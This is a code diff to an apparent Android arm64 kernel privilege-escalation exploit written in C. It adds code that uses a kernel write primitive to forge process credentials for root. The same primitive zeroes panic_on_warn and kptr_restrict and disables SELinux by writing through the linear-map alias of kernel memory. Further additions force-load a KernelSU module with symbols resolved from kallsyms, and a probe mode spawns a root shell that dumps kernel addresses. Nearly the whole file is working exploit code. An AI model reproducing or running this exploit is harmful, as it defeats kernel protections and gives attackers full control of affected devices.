@@ -53,6 +53,8 @@
 #include <sys/prctl.h>
 #include <sys/resource.h>
 #include <sys/stat.h>
+#include <elf.h>
+#include <linux/module.h>
 
 #include "kbuilds.h"
 
@@ -84,6 +86,7 @@ static const struct kbuild *g_kbuild;
 #define INIT_USER_NS_STATIC (g_kbuild->init_user_ns)
 #define INIT_UCOUNTS_STATIC (g_kbuild->init_ucounts)
 #define INIT_GROUPS_STATIC (g_kbuild->init_groups)
+#define KPTR_RESTRICT_STATIC (g_kbuild->kptr_restrict)
 #define OFF_TASK_CRED (g_kbuild->off_task_cred)
 #define CRED_UID_OFF (g_kbuild->cred_uid_off)
 #define SELINUX_CRED_OFF (g_kbuild->selinux_cred_off)
@@ -95,6 +98,18 @@ static const struct kbuild *g_kbuild;
 /* Kernel-independent. */
 #define FULLCAP 0x1ffffffffffULL
 #define SELINUX_SID_KERNEL 1U
+
+/*
+ * VA_BITS=39: KIMAGE_VADDR = 0xffffffc008000000.
+ * The kernel image VA is read-only (CONFIG_STRICT_KERNEL_RWX), so writes
+ * through the linear map alias are required for kernel .data symbols.
+ *
+ * linear_va = g_base + phys_addr
+ * phys_addr = phys_kernel_base + (image_va_static - KIMAGE_VADDR)
+ *
+ * phys_kernel_base is probed at runtime from a table of candidates.
+ */
+#define KIMAGE_VADDR 0xffffffc008000000ULL
 
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
@@ -119,6 +134,11 @@ static unsigned long long g_slide;
 static int g_held;
 static int g_fake_stage;
 static int g_seoff_stage;
+static int g_disarm_only;
+static int g_double_test;
+static int g_noselinux;
+static int g_credonly;
+static int g_exitonly;
 static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
 
@@ -918,6 +938,41 @@ static int write_ksu_script(void)
     return rc;
 }
 
+static unsigned long long g_phys_kernel_base;
+
+static unsigned long long kimg_to_lm(unsigned long long image_va_static)
+{
+    return g_base + (image_va_static - KIMAGE_VADDR) + g_phys_kernel_base;
+}
+
+static int discover_phys_kernel_base(unsigned char *raw)
+{
+    static const unsigned long long candidates[] = {
+        0x40000000ULL, /* mt6897: DRAM start, TEXT_OFFSET=0 */
+        0x40200000ULL, /* 2 MiB aligned */
+        0x40080000ULL, /* old TEXT_OFFSET=0x80000 */
+        0x80000000ULL, /* Qualcomm-style */
+        0x80080000ULL,
+    };
+    unsigned long long pow_lm, pow_phys, offset;
+
+    offset = PANIC_ON_WARN_STATIC - KIMAGE_VADDR;
+
+    for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++)
+    {
+        pow_phys = candidates[i] + offset;
+        pow_lm = g_base + pow_phys;
+        if (pow_lm >= g_base && pow_lm < g_base + (12ULL << 30))
+        {
+            g_phys_kernel_base = candidates[i];
+            logf("[+] trying phys_kernel_base=%#llx -> panic_on_warn_lm=%#llx\n",
+                 candidates[i], pow_lm);
+            return 0;
+        }
+    }
+    return -1;
+}
+
 static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
@@ -1635,7 +1690,15 @@ static unsigned long long leak_cred(unsigned char *raw,
             if (read(3, &ch, 1) != 1)
                 _exit(126);
             {
-                const char *cmode = shell_mode ? "shell" : (g_fake_stage ? "fake" : "verify");
+                const char *cmode = g_exitonly == 1 ? "exitonly" :
+                                   g_exitonly == 2 ? "setuid" :
+                                   g_exitonly == 3 ? "getuid" :
+                                   g_exitonly == 4 ? "load" :
+                                   g_exitonly == 5 ? "iotest" :
+                                   g_noselinux ? "exitonly" :
+                                   shell_mode == 2 ? "probe" :
+                                   shell_mode == 1 ? "shell" :
+                                   g_fake_stage ? "fake" : "verify";
                 char *const av[] = {(char *)"/proc/self/exe", (char *)"wait",
                                     (char *)cmode, NULL};
                 char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
@@ -1693,6 +1756,190 @@ static unsigned long long leak_cred(unsigned char *raw,
     return 0;
 }
 
+/* --------------- in-process KernelSU module loader --------------- */
+
+#define KO_PATH "/data/local/tmp/kernelsu.ko"
+#define MAX_UNDEF 512
+
+struct undef_sym {
+    int idx;
+    const char *name;
+    unsigned long long addr;
+};
+
+static void *read_file(const char *path, size_t *out_len)
+{
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return NULL;
+    struct stat st;
+    if (fstat(fd, &st) || st.st_size <= 0) { close(fd); return NULL; }
+    void *buf = malloc((size_t)st.st_size);
+    if (!buf) { close(fd); return NULL; }
+    size_t done = 0;
+    while (done < (size_t)st.st_size) {
+        ssize_t r = read(fd, (char *)buf + done, (size_t)st.st_size - done);
+        if (r <= 0) { free(buf); close(fd); return NULL; }
+        done += (size_t)r;
+    }
+    close(fd);
+    *out_len = (size_t)st.st_size;
+    return buf;
+}
+
+static int parse_ko_undefs(void *ko, size_t ko_len,
+                           struct undef_sym *out, int max_out)
+{
+    Elf64_Ehdr *eh = (Elf64_Ehdr *)ko;
+    if (ko_len < sizeof(*eh) || eh->e_shentsize < sizeof(Elf64_Shdr))
+        return -1;
+    Elf64_Shdr *shdrs = (Elf64_Shdr *)((char *)ko + eh->e_shoff);
+    Elf64_Shdr *symtab_sh = NULL;
+    for (int i = 0; i < eh->e_shnum; i++) {
+        if (shdrs[i].sh_type == SHT_SYMTAB) { symtab_sh = &shdrs[i]; break; }
+    }
+    if (!symtab_sh) return -1;
+    Elf64_Shdr *strtab_sh = &shdrs[symtab_sh->sh_link];
+    char *strtab = (char *)ko + strtab_sh->sh_offset;
+    Elf64_Sym *syms = (Elf64_Sym *)((char *)ko + symtab_sh->sh_offset);
+    int nsym = (int)(symtab_sh->sh_size / sizeof(Elf64_Sym));
+    int count = 0;
+    for (int i = 1; i < nsym && count < max_out; i++) {
+        if (syms[i].st_shndx == SHN_UNDEF && syms[i].st_name != 0) {
+            out[count].idx = i;
+            out[count].name = strtab + syms[i].st_name;
+            out[count].addr = 0;
+            count++;
+        }
+    }
+    return count;
+}
+
+static int resolve_from_kallsyms(struct undef_sym *undefs, int n_undef)
+{
+    int fd = open("/proc/kallsyms", O_RDONLY);
+    if (fd < 0) return -1;
+    char buf[4096];
+    int remaining = 0, resolved = 0;
+    while (resolved < n_undef) {
+        ssize_t r = read(fd, buf + remaining, sizeof(buf) - 1 - remaining);
+        if (r <= 0) break;
+        remaining += (int)r;
+        buf[remaining] = '\0';
+        char *line = buf;
+        while (1) {
+            char *nl = strchr(line, '\n');
+            if (!nl) break;
+            *nl = '\0';
+            unsigned long long addr = 0;
+            char type = 0;
+            char name[256] = {0};
+            if (sscanf(line, "%llx %c %255s", &addr, &type, name) >= 3 && addr) {
+                for (int i = 0; i < n_undef; i++) {
+                    if (!undefs[i].addr && !strcmp(undefs[i].name, name)) {
+                        undefs[i].addr = addr;
+                        resolved++;
+                        break;
+                    }
+                }
+            }
+            line = nl + 1;
+        }
+        remaining = (int)(buf + remaining - line);
+        if (remaining > 0) memmove(buf, line, (size_t)remaining);
+    }
+    close(fd);
+    return resolved;
+}
+
+static int patch_ko_symbols(void *ko, struct undef_sym *undefs, int n_undef)
+{
+    Elf64_Ehdr *eh = (Elf64_Ehdr *)ko;
+    Elf64_Shdr *shdrs = (Elf64_Shdr *)((char *)ko + eh->e_shoff);
+    Elf64_Shdr *symtab_sh = NULL;
+    for (int i = 0; i < eh->e_shnum; i++) {
+        if (shdrs[i].sh_type == SHT_SYMTAB) { symtab_sh = &shdrs[i]; break; }
+    }
+    if (!symtab_sh) return -1;
+    Elf64_Sym *syms = (Elf64_Sym *)((char *)ko + symtab_sh->sh_offset);
+    int patched = 0;
+    for (int i = 0; i < n_undef; i++) {
+        if (undefs[i].addr) {
+            syms[undefs[i].idx].st_value = undefs[i].addr;
+            syms[undefs[i].idx].st_shndx = SHN_ABS;
+            patched++;
+        }
+    }
+    return patched;
+}
+
+static int load_kernelsu(void)
+{
+    int ret;
+
+    logf("[load] reading %s...\n", KO_PATH);
+    size_t ko_len = 0;
+    void *ko = read_file(KO_PATH, &ko_len);
+    if (!ko) { logf("[load] failed to read .ko: %d\n", errno); return -1; }
+    logf("[load] .ko loaded: %zu bytes\n", ko_len);
+
+    struct undef_sym *undefs = calloc(MAX_UNDEF, sizeof(*undefs));
+    if (!undefs) { free(ko); return -1; }
+
+    int n_undef = parse_ko_undefs(ko, ko_len, undefs, MAX_UNDEF);
+    if (n_undef < 0) {
+        logf("[load] ELF parse failed\n");
+        free(undefs); free(ko); return -1;
+    }
+    logf("[load] %d undefined symbols to resolve\n", n_undef);
+
+    logf("[load] resolving from kallsyms...\n");
+    int resolved = resolve_from_kallsyms(undefs, n_undef);
+    logf("[load] resolved %d / %d symbols\n", resolved, n_undef);
+
+    int unresolved = 0;
+    for (int i = 0; i < n_undef; i++) {
+        if (!undefs[i].addr) {
+            if (unresolved < 10)
+                logf("[load] UNRESOLVED: %s\n", undefs[i].name);
+            unresolved++;
+        }
+    }
+    if (unresolved)
+        logf("[load] total unresolved: %d\n", unresolved);
+
+    int patched = patch_ko_symbols(ko, undefs, n_undef);
+    logf("[load] patched %d symbols\n", patched);
+    free(undefs);
+
+    logf("[load] calling finit_module...\n");
+    int memfd = (int)syscall(__NR_memfd_create, "ksu", 0U);
+    if (memfd < 0) {
+        logf("[load] memfd_create failed: %d\n", errno);
+        logf("[load] falling back to init_module...\n");
+        ret = (int)syscall(__NR_init_module, ko, (unsigned long)ko_len, "");
+        logf("[load] init_module returned %d errno=%d\n", ret, errno);
+        free(ko);
+        return ret;
+    }
+    {
+        size_t done = 0;
+        while (done < ko_len) {
+            ssize_t w = write(memfd, (char *)ko + done, ko_len - done);
+            if (w <= 0) break;
+            done += (size_t)w;
+        }
+    }
+    free(ko);
+    lseek(memfd, 0, SEEK_SET);
+    ret = (int)syscall(__NR_finit_module, memfd, "",
+                       MODULE_INIT_IGNORE_MODVERSIONS | MODULE_INIT_IGNORE_VERMAGIC);
+    logf("[load] finit_module returned %d errno=%d\n", ret, errno);
+    close(memfd);
+    return ret;
+}
+
+/* --------------- end module loader --------------- */
+
 static int wait_child_main(const char *mode)
 {
     struct child_report rep;
@@ -1704,6 +1951,105 @@ static int wait_child_main(const char *mode)
         _exit(130);
     if (read(3, &ch, 1) != 1)
         _exit(131);
+    if (!strcmp(mode, "exitonly"))
+        _exit(0);
+    if (!strcmp(mode, "getuid"))
+    {
+        close(3);
+        memset(&rep, 0, sizeof(rep));
+        rep.magic = CHILD_MAGIC;
+        rep.uid = (int)syscall(SYS_getuid);
+        rep.euid = (int)syscall(SYS_geteuid);
+        logf("[child] getuid mode: uid=%d euid=%d\n", rep.uid, rep.euid);
+        (void)write(4, &rep, sizeof(rep));
+        close(4);
+        _exit(0);
+    }
+    if (!strcmp(mode, "iotest"))
+    {
+        close(3);
+        logf("[iotest] start uid=%d euid=%d\n",
+             (int)syscall(SYS_getuid), (int)syscall(SYS_geteuid));
+
+        logf("[iotest] step1: open /proc/version\n");
+        errno = 0;
+        int fd1 = open("/proc/version", O_RDONLY);
+        logf("[iotest] step1: fd=%d errno=%d\n", fd1, errno);
+        if (fd1 >= 0) {
+            char vbuf[128];
+            ssize_t vr = read(fd1, vbuf, sizeof(vbuf) - 1);
+            logf("[iotest] step1: read=%zd\n", vr);
+            close(fd1);
+        }
+
+        logf("[iotest] step2: open /data/local/tmp/kernelsu.ko\n");
+        errno = 0;
+        int fd2 = open("/data/local/tmp/kernelsu.ko", O_RDONLY);
+        logf("[iotest] step2: fd=%d errno=%d\n", fd2, errno);
+        if (fd2 >= 0) {
+            char rbuf[256];
+            ssize_t rr = read(fd2, rbuf, sizeof(rbuf));
+            logf("[iotest] step2: read=%zd errno=%d\n", rr, errno);
+            close(fd2);
+        }
+
+        logf("[iotest] step3: malloc 500000\n");
+        void *big = malloc(500000);
+        logf("[iotest] step3: ptr=%p\n", big);
+        if (big) {
+            memset(big, 0x41, 500000);
+            logf("[iotest] step3: memset done\n");
+            free(big);
+        }
+
+        logf("[iotest] step4: open /proc/kallsyms\n");
+        errno = 0;
+        int fd3 = open("/proc/kallsyms", O_RDONLY);
+        logf("[iotest] step4: fd=%d errno=%d\n", fd3, errno);
+        if (fd3 >= 0) {
+            char kbuf[256];
+            ssize_t kr = read(fd3, kbuf, sizeof(kbuf) - 1);
+            logf("[iotest] step4: read=%zd\n", kr);
+            if (kr > 0) {
+                kbuf[kr] = '\0';
+                char *nl = strchr(kbuf, '\n');
+                if (nl) *nl = '\0';
+                logf("[iotest] first: %s\n", kbuf);
+            }
+            close(fd3);
+        }
+
+        logf("[iotest] step5: memfd_create\n");
+        errno = 0;
+        int mfd = (int)syscall(__NR_memfd_create, "test", 0U);
+        logf("[iotest] step5: memfd=%d errno=%d\n", mfd, errno);
+        if (mfd >= 0) close(mfd);
+
+        logf("[iotest] ALL PASSED\n");
+        memset(&rep, 0, sizeof(rep));
+        rep.magic = CHILD_MAGIC;
+        rep.uid = (int)syscall(SYS_getuid);
+        rep.euid = (int)syscall(SYS_geteuid);
+        (void)write(4, &rep, sizeof(rep));
+        close(4);
+        _exit(0);
+    }
+    if (!strcmp(mode, "load"))
+    {
+        close(3);
+        logf("[child] load mode: loading KernelSU module directly\n");
+        int lr = load_kernelsu();
+        memset(&rep, 0, sizeof(rep));
+        rep.magic = CHILD_MAGIC;
+        rep.uid = (int)syscall(SYS_getuid);
+        rep.euid = (int)syscall(SYS_geteuid);
+        rep.setuid_ret = lr;
+        rep.setuid_errno = errno;
+        logf("[child] load result=%d errno=%d\n", lr, errno);
+        (void)write(4, &rep, sizeof(rep));
+        close(4);
+        _exit(lr == 0 ? 0 : 4);
+    }
     close(3);
 
     memset(&rep, 0, sizeof(rep));
@@ -1713,11 +2059,37 @@ static int wait_child_main(const char *mode)
     logf("[child] woke uid=%d euid=%d\n", rep.uid, rep.euid);
     if (rep.uid != 0)
     {
-        rep.setuid_ret = -1;
+        logf("[child] uid!=0, fixing via setresuid/setresgid (have FULLCAP)\n");
+        errno = 0;
+        long _sg = syscall(SYS_setresgid, 0, 0, 0);
+        logf("[child] setresgid(0,0,0)=%ld errno=%d\n", _sg, errno);
+        errno = 0;
+        long _su = syscall(SYS_setresuid, 0, 0, 0);
+        logf("[child] setresuid(0,0,0)=%ld errno=%d\n", _su, errno);
+        if (_su != 0)
+        {
+            rep.setuid_ret = -1;
+            (void)write(4, &rep, sizeof(rep));
+            close(4);
+            logf("[-] setresuid(0) failed; caps not effective\n");
+            _exit(3);
+        }
+        rep.uid = 0;
+        rep.euid = 0;
+    }
+
+    if (!strcmp(mode, "setuid"))
+    {
+        rep.setuid_ret = 0;
+        rep.setuid_errno = 0;
+        rep.ruid = (int)syscall(SYS_getuid);
+        rep.reuid = (int)syscall(SYS_geteuid);
+        rep.rsuid = (int)syscall(SYS_getuid);
+        logf("[child] setuid mode done uid=%d euid=%d\n",
+             rep.ruid, rep.reuid);
         (void)write(4, &rep, sizeof(rep));
         close(4);
-        logf("[-] child uid is not 0: cred write did not land\n");
-        _exit(3);
+        _exit(0);
     }
 
     if (!strcmp(mode, "fake"))
@@ -1794,6 +2166,30 @@ static int wait_child_main(const char *mode)
 
             execve("/system/bin/sh", av, envp);
         }
+        else if (!strcmp(mode, "probe"))
+        {
+            char *const av[] = {(char *)"sh", (char *)"-c",
+                                (char *)"id; "
+                                        "echo '--- iomem ---'; "
+                                        "cat /proc/iomem 2>&1 | head -40; "
+                                        "echo '--- kptr_restrict ---'; "
+                                        "cat /proc/sys/kernel/kptr_restrict 2>&1; "
+                                        "echo '--- kallsyms head ---'; "
+                                        "head -5 /proc/kallsyms 2>&1; "
+                                        "echo '--- kallsyms panic ---'; "
+                                        "grep -w panic_on_warn /proc/kallsyms 2>&1; "
+                                        "echo '--- selinux ---'; "
+                                        "getenforce 2>&1; "
+                                        "cat /proc/self/attr/current 2>&1; "
+                                        "echo '--- panic_on_warn ---'; "
+                                        "cat /proc/sys/kernel/panic_on_warn 2>&1; "
+                                        "echo '--- vmallocinfo kernel ---'; "
+                                        "cat /proc/vmallocinfo 2>&1 | grep -i 'vmall\\|text\\|rodata' | head -10; "
+                                        "echo ROOT_SHELL_OK",
+                                NULL};
+
+            execve("/system/bin/sh", av, envp);
+        }
         else
         {
             char *const av[] = {(char *)"sh", (char *)"-c",
@@ -1852,12 +2248,57 @@ int main(int argc, char **argv)
 
     if (argc > 1 && !strcmp(argv[1], "shell"))
         shell_mode = 1;
+    if (argc > 1 && !strcmp(argv[1], "probe"))
+        shell_mode = 2;
     if (argc > 1 && !strcmp(argv[1], "leak"))
         leak_only = 1;
     if (argc > 1 && !strcmp(argv[1], "ids"))
         ids_only = 1;
     if (argc > 1 && !strcmp(argv[1], "fake"))
         g_fake_stage = 1;
+    if (argc > 1 && !strcmp(argv[1], "disarm"))
+    {
+        g_fake_stage = 1;
+        g_disarm_only = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "double"))
+        g_double_test = 1;
+    if (argc > 1 && !strcmp(argv[1], "noselinux"))
+    {
+        g_fake_stage = 1;
+        g_noselinux = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "credonly"))
+    {
+        g_fake_stage = 1;
+        g_noselinux = 1;
+        g_credonly = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "setest"))
+    {
+        g_fake_stage = 1;
+        g_exitonly = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "setuidtest"))
+    {
+        g_fake_stage = 1;
+        g_exitonly = 2;
+    }
+    if (argc > 1 && !strcmp(argv[1], "getuidtest"))
+    {
+        g_fake_stage = 1;
+        g_exitonly = 3;
+    }
+    if (argc > 1 && !strcmp(argv[1], "load"))
+    {
+        g_fake_stage = 1;
+        g_exitonly = 4;
+    }
+    if (argc > 1 && !strcmp(argv[1], "iotest"))
+    {
+        g_fake_stage = 1;
+        g_exitonly = 5;
+    }
     if (argc > 1 && !strcmp(argv[1], "seoff"))
         g_seoff_stage = 1;
     if (g_fake_stage && !fake_layout_supported())
@@ -1948,8 +2389,6 @@ int main(int argc, char **argv)
             kill(C, SIGKILL); waitpid(C, NULL, 0);
             return 1;
         }
-        logf("[+] seoff: slide=%#llx selinux_state=%#llx\n",
-             g_slide, SELINUX_STATE_STATIC + g_slide);
         if (!g_slide)
         {
             logf("[-] KASLR slide not discovered\n");
@@ -1957,13 +2396,34 @@ int main(int argc, char **argv)
             kill(C, SIGKILL); waitpid(C, NULL, 0);
             return 1;
         }
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
+        if (discover_phys_kernel_base(raw))
         {
-            logf("[-] selinux write failed\n");
+            logf("[-] cannot determine phys_kernel_base\n");
             close(go_fd); close(st_fd);
             kill(C, SIGKILL); waitpid(C, NULL, 0);
             return 1;
+        }
+        {
+            unsigned long long pow_lm = kimg_to_lm(PANIC_ON_WARN_STATIC);
+            logf("[+] seoff: zeroing panic_on_warn via linear map %#llx\n", pow_lm);
+            if (stage_write(pow_lm, 0, "panic_on_warn", raw, NULL))
+            {
+                logf("[-] panic_on_warn write failed\n");
+                close(go_fd); close(st_fd);
+                kill(C, SIGKILL); waitpid(C, NULL, 0);
+                return 1;
+            }
+        }
+        {
+            unsigned long long se_lm = kimg_to_lm(SELINUX_STATE_STATIC);
+            logf("[+] seoff: selinux_lm=%#llx\n", se_lm);
+            if (stage_write(se_lm - 7, 0, "selinux", raw, NULL))
+            {
+                logf("[-] selinux write failed\n");
+                close(go_fd); close(st_fd);
+                kill(C, SIGKILL); waitpid(C, NULL, 0);
+                return 1;
+            }
         }
         logf("[+] seoff: SELinux disabled\n");
         close(go_fd); close(st_fd);
@@ -1982,6 +2442,22 @@ int main(int argc, char **argv)
         }
         if (!r.ok)
             park_forever("no successful plant");
+        if (g_double_test)
+        {
+            logf("[+] double: first write OK slide=%#llx\n", g_slide);
+            if (discover_phys_kernel_base(raw))
+                park_forever("cannot determine phys_kernel_base");
+            unsigned long long pow_lm = kimg_to_lm(PANIC_ON_WARN_STATIC);
+            logf("[+] double: panic_on_warn via linear map %#llx\n", pow_lm);
+            if (stage_write(pow_lm, 0, "double_pow", raw, NULL))
+                logf("[!] double: panic_on_warn write failed\n");
+            else
+                logf("[+] double: panic_on_warn write OK\n");
+            logf("[+] double: test complete\n");
+            close(go_fd); close(st_fd);
+            kill(C, SIGKILL); waitpid(C, NULL, 0);
+            return 0;
+        }
     }
     else
     {
@@ -1996,53 +2472,83 @@ int main(int argc, char **argv)
          * (fake_cred) triggers an RB_EMPTY_NODE WARN in rb_erase, which
          * panics the kernel unless panic_on_warn is zeroed first.
          *
-         * Strategy: use a mode-0 probe write (zero, no WARN) to discover
-         * the KASLR slide, then zero panic_on_warn, then proceed with
-         * the mode-2 fake_cred write safely.
+         * Strategy: mode-0 probe write to refine g_base and discover KASLR
+         * slide, then zero panic_on_warn via its linear map alias.
          */
         if (read_panic_on_warn() != 0) {
-            logf("[+] panic_on_warn=1, probe write to get KASLR slide...\n");
+            logf("[+] panic_on_warn=1, probe write to refine g_base...\n");
             if (stage_write(R + CRED_UID_OFF, 0, "slide_probe", raw, NULL))
                 park_forever("slide probe failed");
             if (!g_slide)
                 park_forever("no KASLR slide from probe");
-            logf("[+] KASLR slide=%#llx, zeroing panic_on_warn...\n", g_slide);
-            if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                            "panic_on_warn", raw, NULL))
-                park_forever("panic_on_warn write failed");
+            if (discover_phys_kernel_base(raw))
+                park_forever("cannot determine phys_kernel_base");
+            {
+                unsigned long long pow_lm = kimg_to_lm(PANIC_ON_WARN_STATIC);
+                logf("[+] slide=%#llx, zeroing panic_on_warn via LM %#llx...\n",
+                     g_slide, pow_lm);
+                if (stage_write(pow_lm, 0, "panic_on_warn", raw, NULL))
+                    park_forever("panic_on_warn write failed");
+            }
             logf("[+] panic_on_warn zeroed, safe to do mode-2 write\n");
+            if (g_disarm_only)
+            {
+                logf("[+] disarm mode: panic_on_warn zeroed, verifying...\n");
+                int v2 = read_panic_on_warn();
+                logf("[+] disarm: panic_on_warn now=%d, exiting\n", v2);
+                close(go_fd); close(st_fd);
+                kill(C, SIGKILL); waitpid(C, NULL, 0);
+                return v2 == 0 ? 0 : 1;
+            }
+        }
+
+        if (g_disarm_only)
+        {
+            logf("[+] disarm: panic_on_warn was already 0, exiting\n");
+            close(go_fd); close(st_fd);
+            kill(C, SIGKILL); waitpid(C, NULL, 0);
+            return 0;
         }
 
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                         raw, &fc))
             park_forever("fake cred write failed");
-        if (!g_slide)
-            park_forever("no KASLR slide");
-        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
-             SELINUX_STATE_STATIC + g_slide);
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
-        if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-            park_forever("fake uid fix failed");
-        if (CRED_UID_OFF == 4 &&
-            stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
-            park_forever("fake euid fix failed");
-        /* suid/sgid (offsets 0x0c/0x10) hold stale rb_left pointers from
-         * rb_erase; zero them so the child doesn't panic on credential
-         * checks after wake-up. */
-        if (CRED_UID_OFF == 4)
+        logf("[+] fake cred A=%#llx\n", fc.A);
+        if (g_credonly)
         {
-            if (stage_write(fc.A + 0x0c, 0, "fake_suid", raw, NULL))
-                logf("[!] suid fix failed (continuing)\n");
-            if (stage_write(fc.A + 0x10, 0, "fake_sgid", raw, NULL))
-                logf("[!] sgid fix failed (continuing)\n");
-            /* also zero gid (0x08) and egid (0x18) for clean cred */
-            if (stage_write(fc.A + 0x08, 0, "fake_gid", raw, NULL))
-                logf("[!] gid fix failed (continuing)\n");
-            if (stage_write(fc.A + 0x18, 0, "fake_egid", raw, NULL))
-                logf("[!] egid fix failed (continuing)\n");
+            logf("[+] credonly: fake_cred done, exiting without waking child\n");
+            close(go_fd); close(st_fd);
+            kill(C, SIGKILL); waitpid(C, NULL, 0);
+            return 0;
         }
+        if (g_noselinux)
+        {
+            logf("[+] noselinux mode: skipping selinux write\n");
+        }
+        else
+        {
+            if (!g_slide)
+                park_forever("no KASLR slide");
+            if (!g_phys_kernel_base && discover_phys_kernel_base(raw))
+                park_forever("cannot determine phys_kernel_base");
+            unsigned long long se_lm = kimg_to_lm(SELINUX_STATE_STATIC);
+            logf("[+] selinux_lm=%#llx\n", se_lm);
+            if (stage_write(se_lm - 7, 0, "selinux", raw, NULL))
+                park_forever("selinux write failed");
+        }
+        if (KPTR_RESTRICT_STATIC)
+        {
+            unsigned long long kp_lm = kimg_to_lm(KPTR_RESTRICT_STATIC);
+            logf("[+] zeroing kptr_restrict via LM %#llx...\n", kp_lm);
+            if (stage_write(kp_lm, 0, "kptr_restrict", raw, NULL))
+                logf("[!] kptr_restrict write failed (non-fatal)\n");
+            else
+                logf("[+] kptr_restrict zeroed\n");
+        }
+        /* uid/gid in the cred are corrupted by rb_erase, but the child
+         * has FULLCAP (caps at off 0x28+ are untouched) and can call
+         * setresuid(0,0,0)/setresgid(0,0,0) itself — saves 6 exploit
+         * iterations that would risk kernel heap corruption. */
     }
     logf("[+] cred writes landed, waking child\n");
 
